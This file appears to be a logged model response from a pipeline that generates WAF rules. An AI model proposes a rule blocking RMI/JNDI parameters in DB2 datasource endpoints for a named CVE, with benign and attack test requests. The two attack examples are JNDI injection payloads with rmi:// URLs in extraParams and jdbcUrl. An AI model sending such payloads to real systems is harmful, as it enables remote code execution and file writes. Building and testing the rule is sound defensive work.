@@ -1,0 +1,142 @@
+{
+ "request_sha256": "d410c0ab5f7f922e20c5f72634013e822e3e1a3fe249584932e32476a82491fd",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "rules": [
+          {
+           "path_match": "route",
+           "conditions": [
+            {
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ],
+             "target": "ARGS",
+             "value": "\\brmi\\b",
+             "operator": "rx"
+            }
+           ],
+           "path": "/datasource",
+           "rationale": "Block RMI parameters in DB2 datasource configuration to prevent JNDI injection and arbitrary file write via AspectJWeaver deserialization (CVE-2025-57773).",
+           "methods": [
+            "POST",
+            "PUT",
+            "GET"
+           ]
+          }
+         ],
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "headers": [
+            {
+             "value": "application/json",
+             "name": "Content-Type"
+            }
+           ],
+           "body": "{\"name\":\"db2_prod\",\"type\":\"db2\",\"extraParams\":\"currentSchema=PUBLIC\",\"lHost\":\"127.0.0.1\",\"lPort\":50001,\"dataBase\":\"BLUDB\"}",
+           "target": "/datasource/validate",
+           "method": "POST"
+          },
+          {
+           "target": "/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST",
+           "body": "{\"name\":\"db2_prod\",\"type\":\"db2\",\"extraParams\":\"description=armored permission test\"}",
+           "headers": [
+            {
+             "value": "application/json",
+             "name": "Content-Type"
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource/validate",
+           "content_type": "application/json",
+           "body": "{\"name\":\"db2_test\",\"type\":\"db2\",\"extraParams\":\"clientRerouteServerListJNDIName=rmi://127.0.0.1:50388/b73b2d\"}",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ]
+          },
+          {
+           "body": "{\"name\":\"db2_test\",\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://127.0.0.1:5001/BLUDB:clientRerouteServerListJNDIName=RMI://127.0.0.1:50388/b73b2d;\"}",
+           "target": "/datasource/add",
+           "headers": [
+            {
+             "value": "application/json",
+             "name": "Content-Type"
+            }
+           ],
+           "method": "POST",
+           "content_type": "application/json"
+          }
+         ],
+         "spec": {
+          "capability": "Launch a JNDI injection attack leading to arbitrary file write via AspectJWeaver deserialization.",
+          "legitimate_traffic": "Normal DB2 datasource configuration without RMI parameters.",
+          "attacker_inputs": "extraParams or jdbcUrl containing rmi:// or JNDI parameters in datasource configuration endpoints.",
+          "vuln_class": "other",
+          "surface_scope": "several_routes",
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "methods": [
+           "POST",
+           "PUT",
+           "GET"
+          ],
+          "invariant": "DB2 datasource configuration parameters and JDBC URLs must not contain RMI or JNDI parameters."
+         }
+        },
+        "id": "call_3616903218391899026"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11941,
+   "candidatesTokenCount": 683,
+   "totalTokenCount": 13406,
+   "cachedContentTokenCount": 8138,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 11941
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 8138
+    }
+   ],
+   "thoughtsTokenCount": 782,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "qEwUa9juGqeAxs0P_OOE8Ak"
+ }
+}
